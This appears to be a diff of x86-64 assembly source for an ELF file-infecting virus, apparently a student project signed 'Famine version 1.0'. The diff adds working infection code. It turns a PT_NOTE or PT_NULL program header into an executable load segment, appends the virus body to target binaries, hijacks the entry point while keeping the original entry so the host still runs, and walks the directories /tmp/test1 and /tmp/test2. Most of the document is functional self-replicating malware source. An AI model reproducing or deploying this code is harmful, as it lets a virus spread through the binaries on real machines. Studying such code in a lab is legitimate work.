@@ -46,15 +46,22 @@ _start:
 		sub rsp, RESV_stack
 		call process_root
 		add rsp, RESV_stack
-		
-	
+
+		lea rax, [rel rootdir2]
+		cmp rbx, rax
+		je .exit
+		mov rbx, rax
+		jmp .pre_process_dir
+
 	.exit:
     	cmp qword [rel original_entry], 0
 		je .exit_bare
 		jmp .exit_within
 
 	.exit_within:
-    	mov rax, [rel original_entry]
+		lea rax, [rel _start]
+		sub rax, [rel virus_vaddr]
+		add rax, [rel original_entry]
 		add  rsp, STRUCT_SIZE
 		mov qword [rsp + 40], rax 
 
@@ -148,6 +155,7 @@ process_file:
 
 		lea  rdi, [rbx + r13]        ; end of file
 		sub  rdi, sig_len            ; end of file - sig_len
+		sub  rdi, 16				 ; virus vaddr & original entry slots
 		lea  rsi, [rel signature]    ; signature string
 		mov  rcx, sig_len            ; sig_len
 		.cmp_sig_loop:
@@ -161,6 +169,111 @@ process_file:
 			jmp  .munmap_close        ; already infected skip
 
 	.inject_file:
+		mov  rcx, [rbx + ELF_E_ENTRY]			; ehdr_entry_point
+		mov  [rsp + STASH_EENTRY], rcx	; copy it to the stack
+
+		mov  qword [rsp + 0x38], 0      ; saved phdr = 0
+		mov  qword [rsp + 0x40], 0		; highest pt_load vaddr = 0
+
+		.scan_phs:
+			mov  r14, [rbx + ELF_E_PHOFF]
+			add  r14, rbx               ; &phdr[0]
+			movzx r15d, word [rbx + ELF_E_PHNUM]	; num of phdrs
+
+			.scan_loop:
+				test r15, r15
+				jz   .scan_done
+
+				mov  edx, [r14 + PHDR_P_TYPE]	; p_type
+				cmp  edx, PT_NULL                     ; check for PT_NULL
+				je   .save_ph
+				cmp  edx, PT_NOTE                     ; check for PT_NOTE
+				je   .save_ph
+				cmp  edx, PT_LOAD                     ; check for PT_LOAD
+				jne  .next_ph
+				mov  rax, [r14 + PHDR_P_VADDR]            ; p_vaddr
+				add  rax, [r14 + PHDR_P_MEMSZ]            ; p_memsz
+				cmp  rax, [rsp + 0x40]
+				jbe  .next_ph
+				mov  [rsp + 0x40], rax
+
+				jmp  .next_ph
+
+				.save_ph:
+					cmp  qword [rsp + 0x38], 0
+					jne  .next_ph
+					mov  [rsp + 0x38], r14
+
+				.next_ph:
+					add  r14, PHDR_SIZE
+					dec  r15
+					jmp  .scan_loop
+
+				.scan_done:
+					cmp  qword [rsp + 0x38], 0
+					je   .munmap_close              ; no PT_NULL/NOTE
+
+					mov  r15, [rsp + 0x40]          ; r15 = highest pt_load addr
+					test r15, r15                   ; no PT_LOAD found
+
+					jz   .munmap_close
+					add  r15, PAGE_SIZE - 1
+					and  r15, ~PAGE_MASK            ; r15 = new_vaddr (page-aligned)
+
+		.convert_phdr:
+			mov  r14, r13					; file size
+			add  r14, PAGE_SIZE - 1
+			and  r14, ~PAGE_MASK			; mem page allignement
+
+			lea  r8, [rel _end]
+			lea  rax, [rel _start]
+			sub  r8, rax					; r8 = virus size
+
+			mov  rdi, [rsp + 0x38]						; phdr to convert
+			mov  dword [rdi + PHDR_P_TYPE],   PT_LOAD
+			mov  dword [rdi + PHDR_P_FLAGS],  PF_RX
+			mov  [rdi + PHDR_P_OFFSET], r14				; new phdr offset
+			mov  [rdi + PHDR_P_VADDR],  r15				; new vaddr
+			mov  [rdi + PHDR_P_PADDR],  r15				; new paddr
+			mov  [rdi + PHDR_P_FILESZ], r8				; virus size
+			mov  [rdi + PHDR_P_MEMSZ],  r8				; virus size (no .bss)
+			mov  qword [rdi + PHDR_P_ALIGN], PAGE_SIZE	; P_ALIGN
+
+			mov  [rbx + ELF_E_ENTRY], r15				; overwrite the original entry point
+
+		.inject_virus:
+			mov  rax, SYS_pwrite64
+			mov  rdi, r12						; file's fd
+			lea  rsi, [rel _start]              ; start of the virus
+			mov  rdx, r8                        ; size of the virus
+			mov  r10, r14                       ; new phdr offset
+			syscall
+
+			mov  [rsp + 0x48], r15              ; need pointer, so stash value first
+			mov  rax, r14						; new phdr offset
+			add  rax, r8                        ; new_offset + virus size
+			sub  rax, 16                        ; - 16 (virus vaddr slot)
+
+			mov  rdi, r12
+			lea  rsi, [rsp + 0x48]              ; source = stashed new_vaddr
+			mov  rdx, 8
+			mov  r10, rax
+			mov  rax, SYS_pwrite64
+			syscall
+
+			mov  rax, r14						; new phdr offset
+			add  rax, r8                        ; new_offset + virus size
+			sub  rax, 8                        ; - 8 (original_entry slot)
+
+			mov  rdi, r12
+			lea  rsi, [rsp + STASH_EENTRY]      ; source = stashed host e_entry
+			mov  rdx, 8
+			mov  r10, rax
+			mov  rax, SYS_pwrite64
+			syscall
+
+			mov  rax, r14
+			add  rax, r8                        ; new_offset + PARASITE_SIZE
 
 
 	.munmap_close:
@@ -323,7 +436,7 @@ process_root:
 		syscall
 		call .print_n
 		
-		;; CALL PROCESS FILES
+		call process_file
 
 		lea rsi, [rbp - FILEPATH_OFF]
 		mov rdx, [rbp - FILEPATHSIZE_OFF]
@@ -339,13 +452,68 @@ process_root:
 		syscall
 		ret
 
-cdir:            db ".", 0x0
-pdir:            db "..", 0x0
-nl:              db 0xa
-signature:       db "Famine version 1.0 (c)oded by Yuuta & beddinoa", 0
-sig_len:         equ $ - signature - 1
-rootdir1:        db "/tmp/test1/", 0x0
-rootdir2:        db "/tmp/test2/", 0x0
-parasite_vaddr:  dq 0
-original_entry:  dq 0
+ft_memcpy:
+	test rdx, rdx
+	jz .done
+	xor ecx, ecx
+	.loop:
+		mov al, byte [rdi + rcx]
+		mov byte [rsi + rcx], al
+		inc rcx
+		cmp rcx, rdx
+		jne .loop
+	.done:
+		ret
+
+ft_memset:
+	test rdx, rdx
+	jz .done
+	xor ecx, ecx
+	.loop:
+		mov byte [rsi + rcx], 0
+		inc rcx
+		cmp rcx, rdx
+		jne .loop
+	.done:
+		ret
+
+ft_strcmp:
+	xor ecx, ecx
+	.loop:
+		mov r8b, byte [rsi + rcx]
+		mov r9b, byte [rdi + rcx]
+		test r8b, r8b
+		jz .err
+		test r9b, r9b
+		jz .err
+		cmp r8b, r9b
+		jne .err
+		inc rcx
+		cmp rcx, rdx
+		jne .loop
+		xor eax, eax
+		ret
+	.err:
+		mov eax, 1
+		ret
+
+ft_strlen:
+	xor eax, eax
+	.loop:
+		cmp byte [rdi + rax], 0
+		je .done
+		inc rax
+		jmp .loop
+	.done:
+		ret
+
+cdir:				db ".", 0x0
+pdir:				db "..", 0x0
+nl:					db 0xa
+rootdir1:			db "/tmp/test1/", 0x0
+rootdir2:			db "/tmp/test2/", 0x0
+signature:			db "Famine version 1.0 (c)oded by Yuuta - beddinao"
+sig_len:   			equ $ - signature
+virus_vaddr:		dq 0		; always keep at the end of this file
+original_entry:		dq 0		; always keep at the end of this file
 _end:
